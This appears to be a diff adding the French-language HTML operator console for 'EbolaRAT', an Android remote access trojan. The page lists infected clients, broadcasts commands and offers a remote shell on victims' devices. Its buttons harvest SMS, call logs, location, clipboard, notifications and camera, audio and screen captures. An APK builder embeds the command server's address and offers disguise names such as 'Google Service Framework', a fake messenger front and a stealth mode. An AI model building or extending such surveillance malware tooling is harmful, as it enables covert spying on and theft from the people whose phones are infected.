@@ -1,0 +1,471 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="color-scheme" content="dark">
+  <title>EbolaRAT · Console</title>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect width='24' height='24' rx='5' fill='%23f6b23c'/%3E%3Cpath d='M5 13a7 7 0 0 1 14 0' fill='none' stroke='%230b0e13' stroke-width='2.4' stroke-linecap='round'/%3E%3Ccircle cx='12' cy='16.5' r='2' fill='%230b0e13'/%3E%3C/svg%3E">
+  <link rel="stylesheet" href="/app.css">
+</head>
+<body>
+  <div id="boot" class="boot" role="status">Connexion à la console…</div>
+
+  <header class="topbar">
+    <div class="brand">
+      <span class="brand-mark" aria-hidden="true">
+        <svg viewBox="0 0 24 24" width="18" height="18"><path d="M5 13a7 7 0 0 1 14 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/><path d="M8.5 13a3.5 3.5 0 0 1 7 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.8" r="1.8" fill="currentColor"/></svg>
+      </span>
+      <span class="brand-name">EbolaRAT</span>
+      <span class="brand-sub">Console</span>
+    </div>
+
+    <div class="server-bar" aria-label="État du serveur">
+      <span id="server-pill" class="pill pill-off"><span class="dot"></span><span id="server-pill-text">Serveur arrêté</span></span>
+      <span id="server-addr" class="mono muted">—</span>
+      <span class="stat-inline">Clients <strong id="count-clients">0</strong></span>
+      <span class="stat-inline">En attente <strong id="count-pending">0</strong></span>
+    </div>
+
+    <div class="server-actions">
+      <button id="btn-srv-start" class="btn btn-primary" type="button">Démarrer</button>
+      <button id="btn-srv-restart" class="btn" type="button">Redémarrer</button>
+      <button id="btn-srv-stop" class="btn btn-danger" type="button">Arrêter</button>
+    </div>
+
+    <div id="conn-state" class="conn" title="État de la synchronisation avec la console">
+      <span class="dot"></span><span id="conn-text">Synchro…</span>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" aria-label="Navigation et clients">
+      <nav class="side-nav" aria-label="Vues">
+        <button type="button" class="nav-item is-active" id="nav-overview" data-nav="overview">
+          <svg viewBox="0 0 24 24" width="16" height="16" aria-hidden="true"><rect x="3" y="3" width="7" height="7" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.8"/><rect x="14" y="3" width="7" height="7" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.8"/><rect x="3" y="14" width="7" height="7" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.8"/><rect x="14" y="14" width="7" height="7" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.8"/></svg>
+          Vue d’ensemble
+        </button>
+        <button type="button" class="nav-item" id="nav-files" data-nav="files">
+          <svg viewBox="0 0 24 24" width="16" height="16" aria-hidden="true"><path d="M3 7a2 2 0 0 1 2-2h4l2 2h8a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7z" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round"/></svg>
+          Fichiers reçus
+          <span id="nav-files-count" class="badge">0</span>
+        </button>
+        <button type="button" class="nav-item" id="nav-build" data-nav="build">
+          <svg viewBox="0 0 24 24" width="16" height="16" aria-hidden="true"><path d="M14.5 3.5l6 6-3 3-2-2-7.5 7.5a2.1 2.1 0 0 1-3-3L12.5 7.5l-2-2 3-3z" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round"/></svg>
+          Compiler l’APK
+        </button>
+        <button type="button" class="nav-item" id="nav-bot" data-nav="bot">
+          <svg viewBox="0 0 24 24" width="16" height="16" aria-hidden="true"><path d="M4 5h16a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2h-6l-4 3v-3H4a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2z" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round"/></svg>
+          Bot Telegram
+          <span id="nav-bot-dot" class="dot dot-off" title="État du bot Telegram"></span>
+        </button>
+      </nav>
+
+      <section class="clients-section" aria-label="Clients connectés">
+        <div class="section-head">
+          <h2>Clients</h2>
+          <span id="clients-count" class="badge">0</span>
+        </div>
+        <input id="client-search" class="input search" type="search" placeholder="Filtrer par nom, modèle, IP…" aria-label="Filtrer les clients" autocomplete="off">
+        <ul id="client-list" class="client-list"></ul>
+        <p id="client-empty" class="empty small">Aucun client connecté pour l’instant.</p>
+      </section>
+
+      <footer class="side-foot">
+        <div class="storage-row"><span>Fichiers Dumps</span><strong id="side-files">0</strong></div>
+        <div class="storage-row"><span>Taille Dumps</span><strong id="side-dumps-size">0 o</strong></div>
+        <div class="storage-row"><span>Disque libre</span><strong id="side-disk">—</strong></div>
+      </footer>
+    </aside>
+
+    <main class="main">
+      <div id="conn-banner" class="banner banner-error" role="alert" hidden>Connexion à la console perdue. Nouvelle tentative automatique…</div>
+
+      <!-- Vue d'ensemble -->
+      <section id="view-overview" class="view" aria-labelledby="title-overview">
+        <div class="view-head">
+          <div>
+            <h1 id="title-overview">Vue d’ensemble</h1>
+            <p class="sub">Pilotez le serveur et les clients connectés depuis le navigateur.</p>
+          </div>
+        </div>
+
+        <div class="tiles">
+          <div class="tile">
+            <span class="tile-label">Clients connectés</span>
+            <strong id="ov-clients" class="tile-value">0</strong>
+            <span id="ov-clients-sub" class="tile-sub">—</span>
+          </div>
+          <div class="tile">
+            <span class="tile-label">Client sélectionné</span>
+            <strong id="ov-active" class="tile-value tile-name">Aucun</strong>
+            <span id="ov-active-sub" class="tile-sub">—</span>
+          </div>
+          <div class="tile">
+            <span class="tile-label">Commandes en attente</span>
+            <strong id="ov-pending" class="tile-value">0</strong>
+            <span class="tile-sub">File de reconnexion</span>
+          </div>
+          <div class="tile">
+            <span class="tile-label">Stockage Dumps</span>
+            <strong id="ov-dumps" class="tile-value tile-small">0 o</strong>
+            <span id="ov-dumps-sub" class="tile-sub">0 fichier</span>
+          </div>
+        </div>
+
+        <div class="overview-grid">
+          <div class="card">
+            <div class="card-head">
+              <h2>Bot Telegram</h2>
+              <span id="ov-bot-pill" class="pill pill-off">Arrêté</span>
+            </div>
+            <p id="ov-bot-desc" class="hint">Interface secondaire : démarrez ou arrêtez le bot séparément du serveur de commandes.</p>
+            <div class="bot-actions">
+              <button class="btn btn-primary bot-action" data-bot-action="start" type="button">Démarrer le bot</button>
+              <button class="btn bot-action" data-bot-action="restart" type="button">Redémarrer</button>
+              <button class="btn btn-danger bot-action" data-bot-action="stop" type="button">Arrêter</button>
+              <button id="btn-bot-open" class="btn-link" type="button">Voir le journal</button>
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-head">
+              <h2>Diffusion</h2>
+              <span class="hint">Envoyer une commande à tous les clients actifs</span>
+            </div>
+            <form id="broadcast-form" class="composer" autocomplete="off">
+              <label class="sr-only" for="broadcast-input">Commande à diffuser</label>
+              <input id="broadcast-input" class="input mono" placeholder="Ex. getIP, deviceInfo, getSMS inbox…">
+              <button id="broadcast-send" class="btn btn-primary" type="submit">Diffuser</button>
+            </form>
+          </div>
+        </div>
+
+        <div class="card card-feed">
+          <div class="card-head">
+            <h2>Activité récente</h2>
+            <span class="hint">Toutes les réponses, connexions et commandes</span>
+          </div>
+          <div id="feed-global" class="feed" role="log" aria-label="Activité récente"></div>
+        </div>
+      </section>
+
+      <!-- Fichiers -->
+      <section id="view-files" class="view" aria-labelledby="title-files" hidden>
+        <div class="view-head">
+          <div>
+            <h1 id="title-files">Fichiers reçus</h1>
+            <p class="sub">Captures, photos, vidéos, audios et fichiers déposés dans Dumps/.</p>
+          </div>
+          <button id="btn-files-refresh" class="btn" type="button">Actualiser</button>
+        </div>
+        <div id="files-list" class="files-grid"></div>
+        <p id="files-empty" class="empty" hidden>Aucun fichier reçu pour l’instant.</p>
+      </section>
+
+      <!-- Client sélectionné -->
+      <section id="view-client" class="view" aria-labelledby="client-name" hidden>
+        <div class="client-head card">
+          <div class="client-ident">
+            <span id="client-avatar" class="avatar large" aria-hidden="true">?</span>
+            <div class="client-titles">
+              <div class="client-name-row">
+                <h1 id="client-name">—</h1>
+                <span id="client-state" class="pill">—</span>
+                <span id="client-active-badge" class="pill pill-active" hidden>Sélectionné</span>
+                <span id="client-shell-badge" class="pill pill-shell" hidden>Shell</span>
+                <span id="client-reconnect-badge" class="pill pill-warn" hidden></span>
+              </div>
+              <p id="client-sub" class="sub mono">—</p>
+              <p id="client-ids" class="ids mono">—</p>
+            </div>
+          </div>
+          <div class="client-tools">
+            <button id="btn-label-edit" class="btn" type="button">Renommer</button>
+            <button id="btn-label-clear" class="btn" type="button" hidden>Retirer le nom</button>
+            <button id="btn-disconnect" class="btn btn-danger" type="button">Déconnecter</button>
+          </div>
+          <form id="label-form" class="label-form" autocomplete="off" hidden>
+            <label class="sr-only" for="label-input">Nom du client</label>
+            <input id="label-input" class="input" maxlength="32" placeholder="Lettres, chiffres, _ ou - (max 32)" pattern="[A-Za-z][A-Za-z0-9_\-]{0,31}">
+            <button class="btn btn-primary" type="submit">Enregistrer</button>
+            <button id="btn-label-cancel" class="btn" type="button">Annuler</button>
+          </form>
+          <p id="client-offline-note" class="banner banner-warn" hidden>Ce client est hors ligne. Les actions seront disponibles à sa reconnexion automatique.</p>
+          <details id="client-diag" class="client-diag" hidden>
+            <summary id="client-diag-summary">Diagnostic de connexion</summary>
+            <pre id="client-diag-text" class="build-log" aria-label="Diagnostic client"></pre>
+          </details>
+        </div>
+
+        <div class="client-grid">
+          <div class="workspace card">
+            <div class="tabs" role="tablist" aria-label="Espace de travail">
+              <button class="tab is-active" id="tab-conversation" role="tab" aria-selected="true" aria-controls="panel-conversation" type="button">Conversation</button>
+              <button class="tab" id="tab-shell" role="tab" aria-selected="false" aria-controls="panel-shell" type="button">Shell</button>
+            </div>
+
+            <div id="panel-conversation" class="tab-panel" role="tabpanel" aria-labelledby="tab-conversation">
+              <div id="feed-client" class="feed" role="log" aria-label="Conversation du client"></div>
+              <form id="raw-form" class="composer composer-bottom" autocomplete="off">
+                <label class="sr-only" for="raw-input">Commande libre</label>
+                <input id="raw-input" class="input mono" placeholder="Commande libre pour ce client…">
+                <button id="raw-send" class="btn btn-primary" type="submit">Envoyer</button>
+              </form>
+            </div>
+
+            <div id="panel-shell" class="tab-panel" role="tabpanel" aria-labelledby="tab-shell" hidden>
+              <div id="shell-inactive" class="shell-inactive">
+                <p>Le mode shell exécute les commandes directement sur l’appareil, sans préfixe. Les actions classiques sont mises en pause tant que le shell est actif.</p>
+                <button id="btn-shell-enter" class="btn btn-primary" type="button">Entrer en mode shell</button>
+              </div>
+              <div id="shell-active" class="shell-active" hidden>
+                <div class="banner banner-shell">Mode shell actif sur ce client. Saisissez une commande shell puis validez.</div>
+                <div id="shell-output" class="terminal" role="log" aria-label="Sortie du shell"></div>
+                <form id="shell-form" class="composer composer-bottom" autocomplete="off">
+                  <span class="prompt" aria-hidden="true">$</span>
+                  <label class="sr-only" for="shell-input">Commande shell</label>
+                  <input id="shell-input" class="input mono" placeholder="Commande shell…">
+                  <button id="shell-send" class="btn btn-primary" type="submit">Envoyer</button>
+                  <button id="btn-shell-exit" class="btn btn-danger" type="button">Quitter</button>
+                </form>
+              </div>
+            </div>
+          </div>
+
+          <aside id="actions-card" class="actions card" aria-label="Actions client">
+            <div class="card-head">
+              <h2>Actions</h2>
+              <span id="actions-note" class="hint"></span>
+            </div>
+
+            <div class="action-group">
+              <h3>Appareil</h3>
+              <div class="btn-grid">
+                <button class="btn action" data-command="deviceInfo" type="button">Informations</button>
+                <button class="btn action" data-command="getIP" type="button">Adresse IP</button>
+                <button class="btn action" data-command="getMACAddress" type="button">Adresse MAC</button>
+                <button class="btn action" data-command="getSimDetails" type="button">Carte SIM</button>
+                <button class="btn action" data-command="getClipData" type="button">Presse-papiers</button>
+                <button class="btn action" data-command="camList" type="button">Caméras</button>
+                <button class="btn action" data-command="getLocation" type="button">Localisation</button>
+              </div>
+            </div>
+
+            <div class="action-group">
+              <h3>Communications</h3>
+              <div class="btn-grid">
+                <button class="btn action" data-command="getSMS inbox" type="button">SMS reçus</button>
+                <button class="btn action" data-command="getSMS sent" type="button">SMS envoyés</button>
+                <button class="btn action" data-command="getCallLogs" type="button">Journal d’appels</button>
+                <button class="btn action" data-command="clearNotifications" type="button">Effacer les notifications</button>
+              </div>
+              <div class="inline-arg">
+                <label for="notif-count">Notifications</label>
+                <input id="notif-count" class="input tiny" type="number" min="1" max="100" value="30" inputmode="numeric">
+                <button class="btn action" data-command="getNotifications" data-arg-input="#notif-count" data-arg-min="1" data-arg-max="100" type="button">Demander</button>
+              </div>
+            </div>
+
+            <div class="action-group">
+              <h3>Média</h3>
+              <div class="btn-grid">
+                <button class="btn action" data-command="screenshot" type="button">Capture d’écran</button>
+                <button class="btn action" data-command="startAudio" type="button">Démarrer l’audio</button>
+                <button class="btn action" data-command="stopAudio" type="button">Arrêter l’audio</button>
+                <button class="btn action" data-command="stopVideo" type="button">Arrêter la vidéo</button>
+              </div>
+              <div class="inline-arg">
+                <label for="camera-index">Caméra</label>
+                <input id="camera-index" class="input tiny" type="number" min="0" value="0" inputmode="numeric">
+                <button class="btn action" data-command="takepic" data-arg-input="#camera-index" data-arg-min="0" type="button">Photo</button>
+                <button class="btn action" data-command="startVideo" data-arg-input="#camera-index" data-arg-min="0" type="button">Vidéo</button>
+              </div>
+            </div>
+
+            <div class="action-group">
+              <h3>Divers</h3>
+              <div class="inline-arg">
+                <label for="vibrate-count">Vibration</label>
+                <input id="vibrate-count" class="input tiny" type="number" min="1" max="10" value="1" inputmode="numeric">
+                <button class="btn action" data-command="vibrate" data-arg-input="#vibrate-count" data-arg-min="1" data-arg-max="10" type="button">Vibrer (1–10)</button>
+              </div>
+            </div>
+          </aside>
+        </div>
+      </section>
+
+      <!-- Compilation APK -->
+      <section id="view-build" class="view" aria-labelledby="title-build" hidden>
+        <div class="view-head">
+          <div>
+            <h1 id="title-build">Compiler l’APK</h1>
+            <p class="sub">Générez un APK personnalisé avec la même chaîne de build que <span class="mono">ebolarat.py --build</span>.</p>
+          </div>
+          <button id="btn-build-refresh" class="btn" type="button">Actualiser</button>
+        </div>
+
+        <div id="build-availability" class="env-chips" aria-label="Prérequis de compilation"></div>
+        <p id="build-availability-note" class="banner banner-warn" hidden></p>
+
+        <div class="build-grid">
+          <form id="build-form" class="card build-form" autocomplete="off" novalidate>
+            <div class="card-head">
+              <h2>Paramètres de l’APK</h2>
+              <span class="hint">Valeurs intégrées à l’APK</span>
+            </div>
+
+            <div class="field-row">
+              <div class="field">
+                <label for="build-ip">IP / hôte du serveur</label>
+                <input id="build-ip" class="input mono" type="text" placeholder="ex. 192.168.1.174 ou vps.mondomaine.com" spellcheck="false" required>
+              </div>
+              <div class="field">
+                <label for="build-port">Port</label>
+                <input id="build-port" class="input" type="number" min="1" max="65535" value="3389" inputmode="numeric" required>
+              </div>
+            </div>
+
+            <div class="field">
+              <label for="build-app-name">Nom affiché de l’application</label>
+              <input id="build-app-name" class="input" type="text" maxlength="80" placeholder="Google Service Framework">
+              <span class="hint">Nom d’installation visible sur le téléphone. Vide = nom par défaut.</span>
+            </div>
+
+            <div class="field">
+              <label for="build-apk-name">Nom du fichier APK</label>
+              <input id="build-apk-name" class="input mono" type="text" maxlength="80" placeholder="ex. FAMa_CONNECT.apk" spellcheck="false">
+              <span id="build-apk-hint" class="hint">Sans extension, <span class="mono">.apk</span> est ajouté automatiquement.</span>
+            </div>
+
+            <div class="field">
+              <label for="build-icon-file">Icône de l’application (optionnel)</label>
+              <div class="icon-picker">
+                <div id="build-icon-preview" class="icon-preview" hidden><img id="build-icon-img" alt="Aperçu de l’icône"></div>
+                <div class="icon-controls">
+                  <input id="build-icon-file" class="input file-input" type="file" accept="image/png,image/jpeg">
+                  <button id="btn-icon-remove" class="btn btn-danger" type="button" hidden>Retirer l’icône</button>
+                  <span id="build-icon-status" class="hint">PNG ou JPG, 8 Mo max. Sans icône, l’icône par défaut est conservée.</span>
+                </div>
+              </div>
+            </div>
+
+            <fieldset class="field">
+              <legend>Interface de lancement</legend>
+              <div class="radio-cards">
+                <label class="radio-card">
+                  <input type="radio" name="build-ui" id="build-ui-messenger" value="messenger" checked>
+                  <span><strong>Fausse messagerie</strong><small>L’app reste ouverte sur une messagerie locale, icône visible.</small></span>
+                </label>
+                <label class="radio-card">
+                  <input type="radio" name="build-ui" id="build-ui-classic" value="classic">
+                  <span><strong>Classique</strong><small>Démarre le service puis ferme l’écran (mode furtif).</small></span>
+                </label>
+              </div>
+            </fieldset>
+
+            <label id="build-visible-row" class="check-row" hidden>
+              <input type="checkbox" id="build-visible-icon" checked>
+              <span>Forcer l’icône visible dans le lanceur<small>Mode classique uniquement (équivalent à --icon).</small></span>
+            </label>
+
+            <div class="field">
+              <label for="build-token">Token partagé (optionnel)</label>
+              <div class="token-row">
+                <input id="build-token" class="input mono" type="text" maxlength="200" placeholder="Identique à EBOLARAT_TOKEN côté serveur" spellcheck="false" autocomplete="off">
+                <button id="btn-token-generate" class="btn" type="button">Générer</button>
+              </div>
+              <span class="hint">Le token généré, repris de l’historique ou utilisé pour un build est automatiquement écrit dans <span class="mono">EBOLARAT_TOKEN</span> du fichier <span class="mono">.env</span> et appliqué au serveur, sans redémarrage.</span>
+              <div class="token-active-row">
+                <span class="token-active-label">Token actif du serveur :</span>
+                <code id="build-token-active" class="token-active-value">aucun</code>
+                <button id="btn-token-clear" class="btn btn-danger" type="button" hidden>Désactiver</button>
+              </div>
+              <div class="token-history-wrap">
+                <div class="token-history-head">
+                  <span>Historique des tokens</span>
+                  <span id="build-token-count" class="badge">0</span>
+                </div>
+                <div id="build-token-history" class="token-history"></div>
+                <p id="build-token-empty" class="hint">Aucun token enregistré pour l’instant.</p>
+              </div>
+            </div>
+
+            <div class="build-submit">
+              <button id="build-submit" class="btn btn-primary btn-wide" type="submit">Compiler l’APK</button>
+              <span class="hint">Environ 1 à 2 minutes. Ne pas arrêter le bot pendant la compilation.</span>
+            </div>
+          </form>
+
+          <div class="build-side">
+            <div class="card">
+              <div class="card-head">
+                <h2>Compilation</h2>
+                <span id="build-job-badge" class="pill pill-off">Aucune</span>
+              </div>
+              <div id="build-job-panel">
+                <p id="build-job-empty" class="empty small">Aucune compilation pour l’instant.</p>
+                <div id="build-job-live" hidden>
+                  <div id="build-job-banner" class="banner"></div>
+                  <dl id="build-job-meta" class="meta-list"></dl>
+                  <div id="build-job-actions" class="build-job-actions" hidden>
+                    <a id="build-download" class="btn btn-primary" href="#" download>Télécharger l’APK</a>
+                    <span id="build-output-size" class="hint"></span>
+                  </div>
+                  <pre id="build-log" class="build-log" aria-label="Journal de compilation"></pre>
+                </div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head">
+                <h2>APK compilés</h2>
+                <span class="hint">Dans web_builds/</span>
+              </div>
+              <div id="build-artifacts" class="artifact-list"></div>
+              <p id="build-artifacts-empty" class="empty small">Aucun APK compilé pour l’instant.</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Bot Telegram (interface secondaire supervisee) -->
+      <section id="view-bot" class="view" aria-labelledby="title-bot" hidden>
+        <div class="view-head">
+          <div>
+            <h1 id="title-bot">Bot Telegram</h1>
+            <p class="sub">Interface secondaire optionnelle. Le serveur de commandes et la console web restent actifs quand le bot est arrêté.</p>
+          </div>
+          <button id="btn-bot-refresh" class="btn" type="button">Actualiser</button>
+        </div>
+
+        <p id="bot-note" class="banner banner-warn" hidden></p>
+
+        <div class="card">
+          <div class="card-head">
+            <h2>Processus du bot</h2>
+            <span id="bot-pill" class="pill pill-off">Arrêté</span>
+          </div>
+          <div class="bot-actions">
+            <button class="btn btn-primary bot-action" data-bot-action="start" type="button">Démarrer le bot</button>
+            <button class="btn bot-action" data-bot-action="restart" type="button">Redémarrer</button>
+            <button class="btn btn-danger bot-action" data-bot-action="stop" type="button">Arrêter</button>
+          </div>
+          <dl id="bot-meta" class="meta-list"></dl>
+          <p class="hint bot-hint">Le bot lit sa configuration Telegram (<span class="mono">TELEGRAM_BOT_TOKEN</span>, <span class="mono">TELEGRAM_ADMIN_IDS</span>…) dans <span class="mono">.env</span> à chaque démarrage. Quand il tourne, il pilote les mêmes clients, labels et fichiers que cette console.</p>
+        </div>
+
+        <div class="card">
+          <div class="card-head">
+            <h2>Journal du bot</h2>
+            <span class="hint">Dernières lignes de sortie</span>
+          </div>
+          <pre id="bot-log" class="build-log" aria-label="Journal du bot Telegram"></pre>
+        </div>
+      </section>
+    </main>
+  </div>
+
+  <div id="toasts" class="toasts" aria-live="polite"></div>
+  <script src="/app.js"></script>
+</body>
+</html>
